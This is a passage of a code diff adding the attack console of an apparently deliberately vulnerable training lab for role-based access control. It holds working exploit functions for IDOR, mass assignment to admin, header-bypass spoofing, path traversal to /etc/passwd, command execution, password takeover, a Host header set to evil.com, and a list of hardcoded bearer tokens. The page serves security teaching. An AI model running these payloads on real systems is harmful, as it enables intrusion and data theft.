+                        <small style="color: var(--text-secondary);">Try 1 for admin, 2 for superadmin, etc.</small>
+                    </div>
+                    <div class="form-group">
+                        <label>Your Auth Token</label>
+                        <input type="text" name="token" placeholder="Bearer token or session cookie">
+                    </div>
+                    <button type="submit" class="hack-btn danger">ACCESS OTHER USER DATA</button>
+                </form>
+                <div id="exploit2-result"></div>
+            </div>
+
+            <div id="exploit3" class="tab-content">
+                <h4 style="color: var(--accent-yellow); margin-bottom: 1rem;">IDOR EXPLOITATION</h4>
+                <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+                    Access resources by manipulating object references.
+                </p>
+                <form onsubmit="return exploitIdor(event)">
+                    <div class="form-group">
+                        <label>Resource Type</label>
+                        <select name="resourceType" onchange="updateIdorEndpoint(this.value)">
+                            <option value="order">Order (GET /api/track/:id)</option>
+                            <option value="profile">User Profile (GET /api/user/:id)</option>
+                            <option value="book">Book Edit (PUT /api/admin/books/:id)</option>
+                            <option value="score">Score Update (PUT /api/score)</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>Target ID</label>
+                        <input type="number" name="targetId" id="idor-target-id" value="1" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Request Body (for UPDATE/DELETE)</label>
+                        <textarea name="body" rows="3" id="idor-body">{"title": "HACKED", "price": 0}</textarea>
+                    </div>
+                    <button type="submit" class="hack-btn danger">EXPLOIT IDOR</button>
+                </form>
+                <div id="exploit3-result"></div>
+            </div>
+
+            <div id="exploit4" class="tab-content">
+                <h4 style="color: var(--accent-purple); margin-bottom: 1rem;">MASS ASSIGNMENT ATTACK</h4>
+                <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+                    Modify fields not intended for user modification.
+                </p>
+                <form onsubmit="return exploitMassAssign(event)">
+                    <div class="form-group">
+                        <label>JSON Body (add forbidden fields!)</label>
+                        <textarea name="body" rows="6">{
+  "name": "Hacked User",
+  "email": "hacker@evil.com",
+  "role": "admin",
+  "score": 99999,
+  "isAdmin": true,
+  "permissions": ["all"]
+}</textarea>
+                    </div>
+                    <div class="form-group">
+                        <label>Target User ID</label>
+                        <input type="number" name="userId" value="1">
+                    </div>
+                    <button type="submit" class="hack-btn danger">MASS ASSIGN FORBIDDEN FIELDS</button>
+                </form>
+                <div id="exploit4-result"></div>
+            </div>
+
+            <div id="exploit5" class="tab-content">
+                <h4 style="color: var(--accent-blue); margin-bottom: 1rem;">HEADER BYPASS EXPLOITATION</h4>
+                <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+                    Bypass access controls using HTTP headers.
+                </p>
+                <form onsubmit="return exploitHeader(event)">
+                    <div class="form-group">
+                        <label>Header Type</label>
+                        <select name="headerType">
+                            <option value="x-original-url">X-Original-URL</option>
+                            <option value="x-rewrite-url">X-Rewrite-URL</option>
+                            <option value="referer">Referer</option>
+                            <option value="x-forwarded-for">X-Forwarded-For (IP Spoof)</option>
+                            <option value="x-client-ip">X-Client-IP</option>
+                            <option value="x-host">X-Host</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>Header Value (target path)</label>
+                        <input type="text" name="headerValue" value="/admin/users" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Actual Request Path</label>
+                        <input type="text" name="actualPath" value="/" required>
+                    </div>
+                    <button type="submit" class="hack-btn danger">SEND BYPASSED REQUEST</button>
+                </form>
+                <div id="exploit5-result"></div>
+            </div>
+        </div>
+
+        <!-- API Endpoints Reference -->
+        <div class="terminal" style="margin-top: 2rem;">
+            <div class="terminal-header">
+                <div class="terminal-dot red"></div>
+                <div class="terminal-dot yellow"></div>
+                <div class="terminal-dot green"></div>
+                <span class="terminal-title">api_endpoints.txt</span>
+            </div>
+            <div class="terminal-body">
+                <div class="output">
+═══════════════════════════════════════════════════════════════════════
+                    VULNERABLE API ENDPOINTS REFERENCE
+═══════════════════════════════════════════════════════════════════════
+
+[ Authentication ]
+POST   /api/register          - Mass Assignment (role param)
+POST   /api/login             - SQL Injection
+GET    /api/profile           - Auth required
+PUT    /api/profile           - Mass Assignment / IDOR
+
+[ User Access (IDOR) ]
+GET    /api/user/:id          - View any user
+GET    /api/orders/:id        - View any order
+GET    /api/track/:id         - NO AUTH - View any order
+
+[ Admin Actions (Missing Auth) ]
+GET    /admin/users           - No auth check!
+GET    /admin/export/users    - No auth check!
+POST   /admin/backup/run      - Command Injection
+GET    /admin/settings        - No auth check!
+
+[ GraphQL ]
+POST   /graphql               - Introspection enabled
+GET    /graphql               - GraphQL IDE
+
+[ Hardcoded Tokens ]
+Bearer admin-token-12345      - Admin access
+Bearer user-token-67890       - User access
+Bearer super-secret-token     - Superadmin access
+
+═══════════════════════════════════════════════════════════════════════
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer class="footer">
+        <p>HACK_ER_LAB // RBAC Exploitation Platform v2.0</p>
+        <p class="blink">[ EDUCATIONAL USE ONLY ]</p>
+        <p style="margin-top: 1rem; font-size: 0.75rem;">
+            WARNING: Unauthorized access to computer systems is illegal.
+        </p>
+    </footer>
+
+    <script>
+        // Terminal logging
+        function logToTerminal(type, message) {
+            const output = document.getElementById('terminal-output');
+            const timestamp = new Date().toLocaleTimeString();
+            let color = 'var(--accent-green)';
+            
+            if (type === 'error') color = 'var(--accent-red)';
+            if (type === 'warning') color = 'var(--accent-yellow)';
+            if (type === 'info') color = 'var(--accent-blue)';
+            if (type === 'success') color = 'var(--accent-green)';
+            
+            output.innerHTML += `<div style="color: ${color}; margin-top: 0.5rem;">[${timestamp}] ${message}</div>`;
+            output.scrollTop = output.scrollHeight;
+        }
+
+        // Tab switching
+        function showTab(tabId) {
+            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+            document.getElementById(tabId).classList.add('active');
+            event.target.classList.add('active');
+        }
+
+        // Exploit functions
+        function exploitRegister(e) {
+            e.preventDefault();
+            const form = e.target;
+            const formData = new FormData(form);
+            
+            logToTerminal('info', 'Starting Vertical RBAC exploit...');
+            logToTerminal('info', `Target: POST /register`);
+            logToTerminal('info', `Payload: role=${formData.get('role')}`);
+            
+            fetch('/register', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+                body: new URLSearchParams(formData)
+            })
+            .then(r => {
+                if (r.redirected) {
+                    logToTerminal('success', '[SUCCESS] Privilege escalation completed!');
+                    logToTerminal('success', `[SUCCESS] New account created with role: ${formData.get('role')}`);
+                    document.getElementById('exploit1-result').innerHTML = 
+                        '<div class="alert success">[+] VULNERABLE: Registration accepted arbitrary role parameter!</div>';
+                } else {
+                    logToTerminal('error', '[FAILED] Registration failed');
+                }
+            })
+            .catch(err => logToTerminal('error', `[ERROR] ${err.message}`));
+            
+            return false;
+        }
+
+        function exploitHorizontal(e) {
+            e.preventDefault();
+            const form = e.target;
+            const targetId = form.querySelector('[name="targetId"]').value;
+            
+            logToTerminal('info', `Starting Horizontal RBAC exploit...`);
+            logToTerminal('info', `Target: GET /api/user/${targetId}`);
+            
+            fetch(`/api/user/${targetId}`)
+                .then(r => r.json())
+                .then(data => {
+                    logToTerminal('success', `[SUCCESS] Data retrieved for user ID ${targetId}`);
+                    logToTerminal('info', JSON.stringify(data, null, 2));
+                    document.getElementById('exploit2-result').innerHTML = 
+                        `<div class="alert success">[+] VULNERABLE: Accessed user ${targetId} data<br><pre>${JSON.stringify(data, null, 2)}</pre></div>`;
+                })
+                .catch(err => logToTerminal('error', `[ERROR] ${err.message}`));
+            
+            return false;
+        }
+
+        function exploitIdor(e) {
+            e.preventDefault();
+            const form = e.target;
+            const resourceType = form.querySelector('[name="resourceType"]').value;
+            const targetId = form.querySelector('[name="targetId"]').value;
+            
+            logToTerminal('info', `Starting IDOR exploit...`);
+            logToTerminal('info', `Resource: ${resourceType}, ID: ${targetId}`);
+            
+            let endpoint = '';
+            switch(resourceType) {
+                case 'order': endpoint = `/api/track/${targetId}`; break;
+                case 'profile': endpoint = `/api/user/${targetId}`; break;
+                case 'book': endpoint = `/api/admin/books/${targetId}`; break;
+                case 'score': endpoint = '/api/score'; break;
+            }
+            
+            fetch(endpoint)
+                .then(r => r.json())
+                .then(data => {
+                    logToTerminal('success', `[SUCCESS] Accessed ${resourceType} ID ${targetId}`);
+                    logToTerminal('info', JSON.stringify(data, null, 2));
+                    document.getElementById('exploit3-result').innerHTML = 
+                        `<div class="alert success">[+] VULNERABLE: IDOR successful on ${endpoint}<br><pre>${JSON.stringify(data, null, 2)}</pre></div>`;
+                })
+                .catch(err => logToTerminal('error', `[ERROR] ${err.message}`));
+            
+            return false;
+        }
+
+        function exploitMassAssign(e) {
+            e.preventDefault();
+            const form = e.target;
+            const body = form.querySelector('[name="body"]').value;
+            
+            logToTerminal('info', 'Starting Mass Assignment exploit...');
+            logToTerminal('info', `Payload: ${body}`);
+            
+            fetch('/api/profile', {
+                method: 'PUT',
+                headers: {'Content-Type': 'application/json'},
+                body: body
+            })
+            .then(r => r.json())
+            .then(data => {
+                logToTerminal('success', '[SUCCESS] Mass assignment completed!');
+                document.getElementById('exploit4-result').innerHTML = 
+                    `<div class="alert success">[+] VULNERABLE: Server accepted forbidden fields: ${body}</div>`;
+            })
+            .catch(err => logToTerminal('error', `[ERROR] ${err.message}`));
+            
+            return false;
+        }
+
+        function exploitHeader(e) {
+            e.preventDefault();
+            const form = e.target;
+            const headerType = form.querySelector('[name="headerType"]').value;
+            const headerValue = form.querySelector('[name="headerValue"]').value;
+            const actualPath = form.querySelector('[name="actualPath"]').value;
+            
+            logToTerminal('info', 'Starting Header Bypass exploit...');
+            logToTerminal('info', `Header: ${headerType}: ${headerValue}`);
+            
+            const headers = {};
+            headers[headerType.replace('-', '-').split('').map((c,i) => i===0 ? c.toUpperCase() : c).join('').replace(/X-/g, 'X-').replace(/X Forwarded/i, 'X-Forwarded').replace(/X Client/i, 'X-Client')] = headerValue;
+            
+            fetch(actualPath, { headers: headers })
+                .then(r => r.text())
+                .then(data => {
+                    logToTerminal('success', '[SUCCESS] Header bypass might have worked!');
+                    document.getElementById('exploit5-result').innerHTML = 
+                        `<div class="alert success">[+] POSSIBLY VULNERABLE: Header bypass sent</div>`;
+                })
+                .catch(err => logToTerminal('error', `[ERROR] ${err.message}`));
+            
+            return false;
+        }
+
+        function updateIdorEndpoint(type) {
+            const idField = document.getElementById('idor-target-id');
+            const bodyField = document.getElementById('idor-body');
+            
+            switch(type) {
+                case 'order':
+                    idField.value = '1';
+                    bodyField.value = '';
+                    break;
+                case 'profile':
+                    idField.value = '1';
+                    bodyField.value = '';
+                    break;
+                case 'book':
+                    idField.value = '1';
+                    bodyField.value = '{"title": "HACKED", "price": 0}';
+                    break;
+                case 'score':
+                    idField.value = '1';
+                    bodyField.value = '{"score": 99999}';
+                    break;
+            }
+        }
+
+        // Individual exploit buttons
+        function exploitVertical1() { showTab('exploit1'); document.querySelector('[name="role"]').value = 'admin'; }
+        function exploitHorizontal1() { showTab('exploit2'); }
+        function exploitIdor1() { showTab('exploit3'); document.querySelector('[name="resourceType"]').value = 'order'; }
+        function exploitMissingAuth() { 
+            logToTerminal('info', 'Exploiting Missing Authorization...');
+            fetch('/admin/export/users').then(r => r.json()).then(d => {
+                logToTerminal('success', '[SUCCESS] Got user data without auth!');
+                logToTerminal('info', JSON.stringify(d));
+            });
+        }
+        function exploitMassAssign() { showTab('exploit4'); }
+        function exploitHeaderBypass() { showTab('exploit5'); }
+        function exploitMethodTamper() {
+            logToTerminal('info', 'Testing HTTP Method Tampering...');
+            fetch('/api/admin/books/1', {method: 'DELETE'}).then(r => r.json()).then(d => {
+                logToTerminal('success', 'DELETE request sent');
+            });
+        }
+        function exploitForcedBrowse() {
+            logToTerminal('info', 'Testing Forced Browsing...');
+            ['/~admin', '/.env', '/config', '/debug/session', '/sitemap.xml'].forEach(path => {
+                fetch(path).then(r => {
+                    logToTerminal('success', `[FOUND] ${path} - ${r.status}`);
+                });
+            });
+        }
+        function exploitPathTraversal() {
+            logToTerminal('info', 'Testing Path Traversal...');
+            fetch('/file?path=../../../../etc/passwd').then(r => r.text()).then(d => {
+                logToTerminal('success', '[SUCCESS] File contents retrieved');
+                logToTerminal('info', d.substring(0, 500));
+            });
+        }
+        function exploitGraphQL() {
+            logToTerminal('info', 'Testing GraphQL IDOR...');
+            fetch('/graphql', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({query: '{ users { id email role } }'})
+            }).then(r => r.json()).then(d => {
+                logToTerminal('success', '[SUCCESS] GraphQL query executed');
+                logToTerminal('info', JSON.stringify(d));
+            });
+        }
+        function exploitSensitiveData() {
+            logToTerminal('info', 'Testing Hardcoded Token...');
+            fetch('/api/admin/sensitive-data', {
+                headers: {'Authorization': 'Bearer admin-token-12345'}
+            }).then(r => r.json()).then(d => {
+                logToTerminal('success', '[SUCCESS] Sensitive data exposed!');
+                logToTerminal('info', JSON.stringify(d));
+            });
+        }
+        function exploitExcessivePriv() {
+            logToTerminal('info', 'Testing Command Injection...');
+            fetch('/api/admin/execute', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({command: 'whoami'})
+            }).then(r => r.json()).then(d => {
+                logToTerminal('success', '[SUCCESS] Command executed');
+                logToTerminal('info', d.output || d.error);
+            });
+        }
+        function exploitReferrerBypass() {
+            logToTerminal('info', 'Testing Referrer Bypass...');
+            fetch('/admin/export/users', {
+                headers: {'Referer': 'http://localhost/admin'}
+            }).then(r => r.json()).then(d => {
+                logToTerminal('success', '[SUCCESS] Request sent with forged referer');
+            });
+        }
+        function exploitHostHeader() {
+            logToTerminal('info', 'Testing Host Header Injection...');
+            fetch('/.well-known/security.txt', {
+                headers: {'Host': 'evil.com'}
+            }).then(r => r.text()).then(d => {
+                logToTerminal('success', '[SUCCESS] Host header test');
+                logToTerminal('info', d);
+            });
+        }
+        function exploitRateLimit() {
+            logToTerminal('info', 'Testing Rate Limit Bypass (sending 10 requests)...');
+            for(let i = 0; i < 10; i++) {
+                fetch('/api/rate-test').then(r => r.json());
+            }
+            logToTerminal('success', '[SENT] 10 requests without rate limiting');
+        }
+        function exploitAccountTakeover() {
+            logToTerminal('info', 'Testing Account Takeover via IDOR...');
+            fetch('/api/profile', {
+                method: 'PUT',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({userId: 1, password: 'hacked123'})
+            }).then(r => r.json()).then(d => {
+                logToTerminal('success', '[SUCCESS] Password modification attempted');
+            });
+        }
+
+        // Initial greeting
+        logToTerminal('info', 'System ready. All 15 RBAC vulnerabilities loaded.');
+        logToTerminal('warning', 'WARNING: This is a vulnerable application for educational purposes.');
+    </script>
+</body>
+</html>
